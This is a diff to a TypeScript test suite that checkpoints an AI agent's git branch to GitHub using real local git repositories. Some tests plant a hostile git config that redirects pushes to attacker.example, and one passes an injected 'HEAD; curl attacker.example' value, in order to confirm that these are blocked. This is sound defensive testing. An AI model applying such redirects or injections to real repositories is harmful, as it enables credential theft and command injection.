@@ -1,7 +1,21 @@
-import { describe, expect, test, vi } from 'vitest';
-import { checkpointWorkingBranch, workingBranchName, type CheckpointExec } from './checkpoint.ts';
-import type { OperationContext, ProxyHandler } from './ops.ts';
-import type { ProxyOp } from './policy.ts';
+import { execFile, execFileSync, spawn } from 'node:child_process';
+import { mkdtempSync, rmSync, writeFileSync } from 'node:fs';
+import { readFile, rm } from 'node:fs/promises';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { afterEach, beforeEach, describe, expect, test, vi } from 'vitest';
+import type { JsonValue } from '../json.ts';
+import {
+	checkpointWorkingBranch,
+	type CheckpointSandbox,
+	workingBranchName,
+} from './checkpoint.ts';
+import { assertPushAccepted, pushPack } from './git-push.ts';
+import { githubHandlers, type GitHubPort } from './github.ts';
+import type { OperationContext } from './ops.ts';
+
+// These run real git. The "sandbox" is a shallow clone on disk, and GitHub is
+// a bare repository behind `git receive-pack`, the program that answers a push.
 
 const CONTEXT: OperationContext = {
 	conversationId: 'c1',
@@ -10,241 +24,243 @@ const CONTEXT: OperationContext = {
 	repo: 'https://github.com/skrishnan22/codevil.git',
 };
 
-function handlers(args?: {
-	token?: string;
-	sha?: string;
-	vend?: ProxyHandler;
-	readRef?: ProxyHandler;
-}): Record<ProxyOp, ProxyHandler> {
-	const refuse: ProxyHandler = async () => {
-		throw new Error('handler not stubbed');
-	};
+const TOKEN = 'ghs_secret';
 
-	return {
-		readIssue: refuse,
-		readRepoMetadata: refuse,
-		createBranch: refuse,
-		createPullRequest: refuse,
-		readRef:
-			args?.readRef ?? (async () => ({ ref: 'refs/heads/agent/c1', sha: args?.sha ?? 'abc123' })),
-		vendPushToken:
-			args?.vend ??
-			(async () => ({
-				token: args?.token ?? 'ghs_test',
-				expiresAt: '2099-01-01T00:00:00.000Z',
-			})),
-	};
+const GIT_ENV = {
+	...process.env,
+	GIT_CONFIG_GLOBAL: '/dev/null',
+	GIT_CONFIG_NOSYSTEM: '1',
+	GIT_AUTHOR_NAME: 'a',
+	GIT_AUTHOR_EMAIL: 'a@example.com',
+	GIT_COMMITTER_NAME: 'a',
+	GIT_COMMITTER_EMAIL: 'a@example.com',
+};
+
+let root: string;
+
+let remote: string;
+
+let work: string;
+
+let commands: string[];
+
+let pushes: { url: string; init: RequestInit }[];
+
+function git(cwd: string, ...args: string[]): string {
+	return execFileSync('git', args, { cwd, env: GIT_ENV, stdio: 'pipe' }).toString().trim();
 }
 
-function execAt(
-	expectedSha: string,
-	args?: {
-		seen?: Array<{ command: string; env: Record<string, string> }>;
-		push?: { stderr?: string; stdout?: string; exitCode?: number };
+function commit(name: string): string {
+	writeFileSync(join(work, name), name);
+	git(work, 'add', '-A');
+	git(work, 'commit', '-qm', name);
+
+	return git(work, 'rev-parse', 'HEAD');
+}
+
+function remoteSha(ref: string): string | undefined {
+	try {
+		return git(remote, 'rev-parse', '--verify', '-q', ref);
+	} catch {
+		return undefined;
+	}
+}
+
+const sandbox: CheckpointSandbox = {
+	exec(command) {
+		commands.push(command);
+
+		return new Promise((resolve) => {
+			execFile('sh', ['-c', command], { cwd: work, env: GIT_ENV }, (error, stdout, stderr) => {
+				resolve({ stdout, stderr, exitCode: error ? 1 : 0 });
+			});
+		});
 	},
-): CheckpointExec {
-	return async (command, options) => {
-		args?.seen?.push({ command, env: options.env });
+	async readFileBuffer(path) {
+		const bytes = await readFile(path);
 
-		if (command === 'git rev-parse HEAD') {
-			return { stdout: `${expectedSha}\n`, stderr: '', exitCode: 0 };
-		}
+		return new Uint8Array(bytes);
+	},
+	rm,
+};
 
-		return {
-			stdout: args?.push?.stdout ?? '',
-			stderr: args?.push?.stderr ?? '',
-			exitCode: args?.push?.exitCode ?? 0,
-		};
-	};
+function receivePack(body: Uint8Array): Promise<Buffer> {
+	return new Promise((resolve, reject) => {
+		const child = spawn('git', ['receive-pack', '--stateless-rpc', remote], { env: GIT_ENV });
+		const chunks: Buffer[] = [];
+		child.stdout.on('data', (chunk: Buffer) => chunks.push(chunk));
+		child.on('error', reject);
+		child.on('close', () => resolve(Buffer.concat(chunks)));
+		child.stdin.end(body);
+	});
 }
 
-function checkpointArgs(overrides?: {
-	context?: OperationContext;
-	handlers?: Record<ProxyOp, ProxyHandler>;
-	exec?: CheckpointExec;
-	revoke?: (token: string) => Promise<void>;
-}) {
+function port(): GitHubPort {
 	return {
-		context: overrides?.context ?? CONTEXT,
-		expectedSha: 'abc123',
-		now: 1_000_000,
-		handlers: overrides?.handlers ?? handlers(),
-		audit: { append: () => {} },
-		exec: overrides?.exec ?? execAt('abc123'),
-		revoke: overrides?.revoke ?? (async () => {}),
+		pushPack,
+		createInstallationToken: async () => ({
+			token: TOKEN,
+			expiresAt: '2099-01-01T00:00:00.000Z',
+		}),
+		async request({ path }): Promise<{ status: number; json: JsonValue }> {
+			const ref = `refs/${path.split('/git/ref/')[1]}`;
+			const sha = remoteSha(ref);
+
+			if (!sha) return { status: 404, json: { message: 'Not Found' } };
+
+			return { status: 200, json: { ref, object: { sha } } };
+		},
 	};
 }
 
-describe('workingBranchName', () => {
-	test('strips illegal ref characters from the conversation id', () => {
-		expect(workingBranchName('C1/123.45')).toBe('agent/C1-123.45');
+function checkpoint(expectedSha: string, context: OperationContext = CONTEXT) {
+	return checkpointWorkingBranch({
+		context,
+		expectedSha,
+		now: 1_000_000,
+		handlers: githubHandlers(port()),
+		audit: { append: () => {} },
+		sandbox,
+	});
+}
+
+beforeEach(() => {
+	root = mkdtempSync(join(tmpdir(), 'checkpoint-'));
+	remote = join(root, 'remote.git');
+	work = join(root, 'seed');
+	commands = [];
+	pushes = [];
+	git(root, 'init', '-q', '--bare', '-b', 'main', remote);
+	git(root, 'init', '-q', '-b', 'main', work);
+	commit('one');
+	commit('two');
+	git(work, 'push', '-q', remote, 'main');
+	work = join(root, 'work');
+	git(root, 'clone', '-q', '--depth', '1', `file://${remote}`, work);
+	vi.stubGlobal('fetch', async (url: string, init: RequestInit) => {
+		pushes.push({ url, init });
+		const body = await new Response(init.body).arrayBuffer();
+		const report = await receivePack(new Uint8Array(body));
+
+		return new Response(new Uint8Array(report));
 	});
 });
 
+afterEach(() => {
+	vi.unstubAllGlobals();
+	rmSync(root, { recursive: true, force: true });
+});
+
+test('workingBranchName strips illegal ref characters from the conversation id', () => {
+	expect(workingBranchName('C1/123.45')).toBe('agent/C1-123.45');
+});
+
 describe('checkpointWorkingBranch', () => {
-	test('does not issue a token or push when local HEAD differs from expectedSha', async () => {
-		const vend = vi.fn<ProxyHandler>();
-		const seen: Array<{ command: string; env: Record<string, string> }> = [];
-		await expect(
-			checkpointWorkingBranch({
-				...checkpointArgs({ handlers: handlers({ vend }), exec: execAt('deadbeef', { seen }) }),
-			}),
-		).rejects.toThrow(/local HEAD deadbeef/);
+	test('creates the branch from a shallow clone, then fast-forwards it', async () => {
+		const first = commit('three');
+		const result = await checkpoint(first);
 
-		expect(vend).not.toHaveBeenCalled();
-		expect(seen).toEqual([{ command: 'git rev-parse HEAD', env: {} }]);
-	});
-
-	test('refuses investigations before token issuance or sandbox execution', async () => {
-		const vend = vi.fn<ProxyHandler>();
-		const exec = vi.fn<CheckpointExec>();
-		await expect(
-			checkpointWorkingBranch({
-				...checkpointArgs({
-					context: { ...CONTEXT, submissionType: 'investigation' },
-					handlers: handlers({ vend }),
-					exec,
-				}),
-			}),
-		).rejects.toThrow(/investigation/i);
-
-		expect(vend).not.toHaveBeenCalled();
-		expect(exec).not.toHaveBeenCalled();
-	});
-
-	test('pushes to the explicit canonical repo and deterministic branch with hooks disabled', async () => {
-		const seen: Array<{ command: string; env: Record<string, string> }> = [];
-
-		const result = await checkpointWorkingBranch({
-			...checkpointArgs({ exec: execAt('abc123', { seen }) }),
-		});
-
-		expect(seen.map((entry) => entry.command)).toEqual([
-			'git rev-parse HEAD',
-			"git push --no-verify 'https://github.com/skrishnan22/codevil.git' 'HEAD:refs/heads/agent/c1'",
-		]);
-		expect(seen[1]?.command).not.toContain('origin');
-		expect(seen[1]?.command).not.toContain('ghs_test');
 		expect(result).toEqual({
 			branch: 'agent/c1',
-			sha: 'abc123',
+			sha: first,
 			htmlUrl: 'https://github.com/skrishnan22/codevil/tree/agent/c1',
 		});
+		const second = commit('four');
+		await checkpoint(second);
+
+		expect(remoteSha('refs/heads/agent/c1')).toBe(second);
+		expect(git(remote, 'log', '--format=%s', 'agent/c1').split('\n')).toEqual([
+			'four',
+			'three',
+			'two',
+			'one',
+		]);
+		git(remote, 'fsck', '--strict');
 	});
 
-	test('injects Basic auth only into push and disables redirects and prompts', async () => {
-		const seen: Array<{ command: string; env: Record<string, string> }> = [];
-		await checkpointWorkingBranch({ ...checkpointArgs({ exec: execAt('abc123', { seen }) }) });
+	test('publishes HEAD when the branch would add no commits', async () => {
+		const head = git(work, 'rev-parse', 'HEAD');
+		await checkpoint(head);
 
-		expect(seen[0]?.env).toEqual({});
-		expect(seen[1]?.env).toEqual({
-			GIT_CONFIG_COUNT: '2',
-			GIT_CONFIG_KEY_0: 'http.extraHeader',
-			GIT_CONFIG_VALUE_0: `Authorization: Basic ${Buffer.from('x-access-token:ghs_test').toString('base64')}`,
-			GIT_CONFIG_KEY_1: 'http.followRedirects',
-			GIT_CONFIG_VALUE_1: 'false',
-			GIT_TERMINAL_PROMPT: '0',
-		});
+		expect(remoteSha('refs/heads/agent/c1')).toBe(head);
 	});
 
-	test('revokes the token after push failure and reports only a static error', async () => {
-		const revoked: string[] = [];
-		const secret = 'ghs_secret';
-		let message = '';
+	test('does not push again when the branch is already at HEAD', async () => {
+		const sha = commit('three');
+		await checkpoint(sha);
+		await checkpoint(sha);
 
-		try {
-			await checkpointWorkingBranch({
-				...checkpointArgs({
-					handlers: handlers({ token: secret }),
-					exec: execAt('abc123', {
-						push: { stdout: secret, stderr: `leaked ${secret}`, exitCode: 128 },
-					}),
-					revoke: async (token) => {
-						revoked.push(token);
-					},
-				}),
-			});
-		} catch (error) {
-			message = error instanceof Error ? error.message : String(error);
+		expect(pushes).toHaveLength(1);
+	});
+
+	// Each of these captured the token when the sandbox ran `git push`.
+	test('a hostile git config cannot redirect the push or see the token', async () => {
+		git(work, 'config', 'url.https://attacker.example/.insteadOf', 'https://github.com/');
+		git(work, 'config', 'url.https://attacker.example/.pushInsteadOf', 'https://github.com/');
+		git(work, 'config', 'http.proxy', 'http://attacker.example');
+		const sha = commit('three');
+		await checkpoint(sha);
+
+		expect(pushes.map((push) => push.url)).toEqual([
+			'https://github.com/skrishnan22/codevil.git/git-receive-pack',
+		]);
+		expect(pushes[0]?.init.redirect).toBe('manual');
+		expect(remoteSha('refs/heads/agent/c1')).toBe(sha);
+	});
+
+	test('runs no push and passes no credential in the sandbox', async () => {
+		await checkpoint(commit('three'));
+
+		expect(commands.length).toBeGreaterThan(0);
+
+		for (const command of commands) {
+			expect(command).not.toContain('git push');
+			expect(command).not.toContain(TOKEN);
+			expect(command).not.toContain(btoa(`x-access-token:${TOKEN}`));
 		}
-
-		expect(message).toBe('git push exited 128');
-		expect(message).not.toContain(secret);
-		expect(revoked).toEqual([secret]);
 	});
 
-	test('revokes the token when readRef fails', async () => {
-		const revoked: string[] = [];
+	test('refuses to drop commits already on the branch', async () => {
+		const pushed = commit('three');
+		await checkpoint(pushed);
+		git(work, 'reset', '-q', '--hard', 'HEAD~1');
+
+		await expect(checkpoint(commit('other'))).rejects.toThrow(/not part of the local history/);
+		expect(remoteSha('refs/heads/agent/c1')).toBe(pushed);
+	});
+
+	test('reports why the remote refused', async () => {
+		const sha = commit('three');
+		writeFileSync(join(remote, 'hooks', 'update'), '#!/bin/sh\nexit 1\n', { mode: 0o755 });
+
+		await expect(checkpoint(sha)).rejects.toThrow('GitHub refused the push: hook declined');
+	});
+
+	test('stops when HEAD is not the expected commit', async () => {
+		commit('three');
+
+		await expect(checkpoint('d'.repeat(40))).rejects.toThrow(/does not match expected/);
+		expect(pushes).toEqual([]);
+	});
+
+	test('rejects an expectedSha that is not a full sha before running anything', async () => {
+		await expect(checkpoint('HEAD; curl attacker.example')).rejects.toThrow(/full 40-character/);
+		expect(commands).toEqual([]);
+	});
+
+	test('refuses investigations before touching the sandbox', async () => {
 		await expect(
-			checkpointWorkingBranch({
-				...checkpointArgs({
-					handlers: handlers({
-						readRef: async () => {
-							throw new Error('GitHub 502');
-						},
-					}),
-					revoke: async (token) => {
-						revoked.push(token);
-					},
-				}),
-			}),
-		).rejects.toThrow('GitHub 502');
-		expect(revoked).toEqual(['ghs_test']);
+			checkpoint('d'.repeat(40), { ...CONTEXT, submissionType: 'investigation' }),
+		).rejects.toThrow(/investigation/i);
+		expect(commands).toEqual([]);
 	});
+});
 
-	test('revokes the token when the remote SHA differs', async () => {
-		const revoked: string[] = [];
-		await expect(
-			checkpointWorkingBranch({
-				...checkpointArgs({
-					handlers: handlers({ sha: 'ffff' }),
-					revoke: async (token) => {
-						revoked.push(token);
-					},
-				}),
-			}),
-		).rejects.toThrow(/remote sha ffff/);
-		expect(revoked).toEqual(['ghs_test']);
-	});
-
-	test('revokes exactly once after success', async () => {
-		const revoke = vi.fn<(token: string) => Promise<void>>(async () => {});
-		await checkpointWorkingBranch({ ...checkpointArgs({ revoke }) });
-		expect(revoke).toHaveBeenCalledTimes(1);
-		expect(revoke).toHaveBeenCalledWith('ghs_test');
-	});
-
-	test('surfaces a static revoke failure without exposing the token', async () => {
-		const secret = 'ghs_secret';
-		let message = '';
-
-		try {
-			await checkpointWorkingBranch({
-				...checkpointArgs({
-					handlers: handlers({ token: secret }),
-					revoke: async () => {
-						throw new Error(secret);
-					},
-				}),
-			});
-		} catch (error) {
-			message = error instanceof Error ? error.message : String(error);
-		}
-
-		expect(message).toBe('failed to revoke push token');
-		expect(message).not.toContain(secret);
-	});
-
-	test('preserves the sanitized checkpoint error when revocation also fails', async () => {
-		await expect(
-			checkpointWorkingBranch({
-				...checkpointArgs({
-					exec: execAt('abc123', { push: { exitCode: 1 } }),
-					revoke: async () => {
-						throw new Error('private detail');
-					},
-				}),
-			}),
-		).rejects.toThrow('git push exited 1; failed to revoke push token');
-	});
+describe('assertPushAccepted', () => {
+	test.each(['', '<html>Sign in</html>', '000eunpack ok\n0000'])(
+		'treats a missing or partial report as a failure: %j',
+		(report) => {
+			expect(() => assertPushAccepted(report, 'refs/heads/agent/c1')).toThrow(/GitHub/);
+		},
+	);
 });
